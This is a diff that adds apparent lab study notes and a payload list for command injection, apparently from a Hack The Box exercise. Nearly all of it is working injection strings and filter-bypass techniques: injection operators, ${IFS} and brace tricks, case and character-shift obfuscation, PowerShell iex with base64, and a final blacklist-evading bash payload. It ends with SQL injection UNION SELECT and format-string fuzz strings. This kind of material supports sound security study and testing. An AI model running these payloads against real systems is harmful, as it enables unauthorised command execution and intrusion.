@@ -1,0 +1,66 @@
+;id
+|id
+&id
+&&id
+||id
+`id`
+$(id)
+%0aid
+;whoami
+|whoami
+%09id
+${IFS}id
+{id,}
+%0a
+\|
+&&
+\|\|
+$()
+$(tr '!-}' '"-~'<<<[)
+$(tr "[A-Z]" "[a-z]"<<<"WhOaMi")
+$(a="WhOaMi";printf %s "${a,,}")
+$(rev<<<'imaohw')
+WhoAmi
+"whoami"[-1..-20] -join ''
+iex "$('imaohw'[-1..-20] -join '')"
+iex "$([System.Text.Encoding]::Unicode.GetString([System.Convert]::FromBase64String('dwBoAG8AYQBtAGkA')))"
+127.0.0.1%0a%09
+127.0.0.1%0a${IFS}
+127.0.0.1%0a{ls,-la}
+127.0.0.1%0aw'h'o'am'i
+iex "$()"
+`127.0.0.1%0a{ls,-la}`)
+very commonly blacklisted character is the slash (`/`) or backslash (`\`) character
+We can do the same with the `$HOME` or `$PWD` environment variables as well.
+`127.0.0.1${LS_COLORS:10:1}${IFS}`
+we can `echo` a Windows variable (`%HOMEPATH%` -> `\Users\htb-student`), and then specify a starting position (`~6` -> `\htb-student`), and finally specifying a negative end position, which in this case is the length of the username `htb-student` (`-11` -> `\`)
+There are other techniques to produce the required characters without using them, like `shifting characters`. For example, the following Linux command shifts the character we pass by `1`. So, all we have to do is find the character in the ASCII table that is just before our needed character (we can get it with `man ascii`), then add it instead of `[` in the below example. This way, the last printed character would be the one we need:
+127.0.0.1%0a{ls,-la,${PATH:0:1}}   - \n ls -la /
+`127.0.0.1%0aw'h'o'am'i`
+`%09`
+we are using `<<<` to avoid using a pipe `|`, which is a filtered character.
+We may also achieve the same thing on Linux, but we would have to convert the string from `utf-8` to `utf-16` before we `base64` it, as follows:
+Finally, we can decode the b64 string and execute it with a PowerShell sub-shell (`iex "$()"`), as follows:
+1. For some strange reason, encoding it on the CLI did not work. Instead, I used `base64encode.org`. It produced the same output but shorter, unsure why the CLI encode did not work but will follow up.
+2. Both the `bash` and `base64` commands in the payload were blacklisted, so break them up. I tried `\\` which did not work, but `$@` did work.
+3. Finally, the simplest issue took the longest to solve. There is a space in the final payload which was being blocked! It seemed so simple and far back that I overlooked this. So replace space with `${IFS}`.
+Final solution: `%0abas$@h<<<$(ba$@se6$@4${IFS}-d<<<ENCODED_COMMAND)
+`%0abas$@h<<<$(ba$@se6$@4${IFS}-d<<<ENCODED_COMMAND
+user input validation is happening on the front-end
+!`dir`
+!|dir|
+!&quot;;id&quot;
+!dir%00|
+!|dir
+!|/bin/ls -al
+!?x=|
+!ABCD|%8.8x|%8.8x|%8.8x|%8.8x|%8.8x|%8.8x|%8.8x|%8.8x|%8.8x|%8.8x|
+!" UnION SELeCT 1,2,3,4,5`
+!" UnION SELeCT 1,2,3,4`
+!" UnION SELeCT 1,2,3`
+!" UnION SELeCT 1,2`
+!" or ""&"
+!&
+!|
+!`
+!;
